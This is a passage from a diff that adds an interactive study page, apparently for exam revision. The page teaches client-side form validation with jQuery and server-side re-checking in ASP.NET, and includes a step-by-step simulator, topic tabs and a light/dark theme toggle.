+          '<div class="fstep" data-f="3"><b>4 · invalid</b><span>e.preventDefault(); show the message — no request leaves</span></div>' +
+          '<div class="fstep" data-f="4"><b>5 · valid</b><span>form posts → server re-checks data annotations + ModelState</span></div>' +
+        '</div></div>' +
+        '<div class="vcard"><h3 class="vh3">The program to write</h3><pre class="code">' + esc('$("#f").on("submit", function (e) {\n  var u = $.trim($("#uname").val());\n  var p = $.trim($("#pwd").val());\n  var ph = $.trim($("#phone").val());\n  var err = "";\n  if (u === "" || p === "") err = "Username and password are required";\n  else if (!/^[0-9]{10}$/.test(ph)) err = "Phone must be exactly 10 digits";\n  if (err) {\n    e.preventDefault();\n    $("#msg").text(err).css("color", "red");\n  }\n});') + '</pre>' +
+          '<p class="vnote">…and on the server: <code>[Required]</code> / <code>[Phone]</code> data annotations, then <code>if (!ModelState.IsValid) return View(model);</code></p></div>';
+
+      var log = body.querySelector("#vlog");
+      function hl(active) {
+        Array.prototype.forEach.call(body.querySelectorAll(".fstep"), function (f) {
+          f.classList.toggle("on", active.indexOf(Number(f.dataset.f)) >= 0);
+        });
+      }
+      function submit() {
+        var u = body.querySelector("#vu").value.trim();
+        var p = body.querySelector("#vp").value.trim();
+        var ph = body.querySelector("#vph").value.trim();
+        var lines = [];
+        hl([0]);
+        lines.push("$('#f').on('submit') → handler runs");
+        lines.push((u === "" || p === "") ? "username/password: EMPTY → invalid" : "username/password: non-empty → ok");
+        lines.push(/^[0-9]{10}$/.test(ph) ? "phone: matches /^[0-9]{10}$/ → ok" : "phone: '" + ph + "' fails /^[0-9]{10}$/ → invalid");
+        var invalid = (u === "" || p === "" || !/^[0-9]{10}$/.test(ph));
+        if (invalid) {
+          hl([0, 1, 2, 3]);
+          lines.push("e.preventDefault() → no HTTP request leaves the browser");
+          lines.push("→ show the message next to the field");
+        } else {
+          hl([0, 1, 2, 4]);
+          lines.push("valid → the form posts (no preventDefault)");
+          lines.push("server: data annotations + ModelState.IsValid re-check → then save");
+        }
+        log.textContent = lines.join("\n");
+      }
+      body.querySelector("#vgo").addEventListener("click", submit);
+      hl([]);
+    }
+  }
+];
+
+var BUILD = {};
+TOPICS.forEach(function (t) { BUILD[t.id] = t.build; });
+
+/* =========================================================
+   chrome
+   ========================================================= */
+var cur = null;
+
+function render(id) {
+  clearT();
+  var t = TOPICS.filter(function (x) { return x.id === id; })[0] || TOPICS[0];
+  cur = t.id;
+  Array.prototype.forEach.call(tabsEl.querySelectorAll("button"), function (b) {
+    b.setAttribute("aria-pressed", String(b.dataset.id === t.id));
+  });
+  stage.innerHTML =
+    '<div class="vizhead"><span class="vtag">' + esc(t.tag) + '</span><h2>' + esc(t.title) + '</h2></div>' +
+    '<div class="logicbox"><b>One-shot logic</b><p>' + t.logic + '</p></div>' +
+    '<div id="vizbody"></div>' +
+    '<div class="writemark"><h3>Write it for the marks — the mark map</h3><ol class="marks">' +
+      t.marks.map(function (m) { return '<li><b>' + esc(m.m) + '</b><span>' + m.t + '</span></li>'; }).join("") +
+    '</ol></div>';
+  BUILD[t.id](document.getElementById("vizbody"));
+}
+
+tabsEl.innerHTML = TOPICS.map(function (t) {
+  return '<button data-id="' + t.id + '" aria-pressed="false">' + esc(t.nav) + '<em>' + esc(t.u) + '</em></button>';
+}).join("");
+tabsEl.addEventListener("click", function (e) {
+  var b = e.target.closest("button[data-id]"); if (!b) return;
+  try { history.replaceState(null, "", "#" + b.dataset.id); } catch (err) {}
+  render(b.dataset.id);
+  window.scrollTo(0, 0);
+});
+
+document.getElementById("theme").addEventListener("click", function () {
+  var n = document.documentElement.getAttribute("data-theme") === "light" ? "dark" : "light";
+  document.documentElement.setAttribute("data-theme", n);
+  try { localStorage.setItem("csit6.theme", n); } catch (e) {}
+});
+
+var initial = (location.hash || "").replace(/^#/, "");
+render(initial || "flow");
+})();
+</script>
+</body>
+</html>
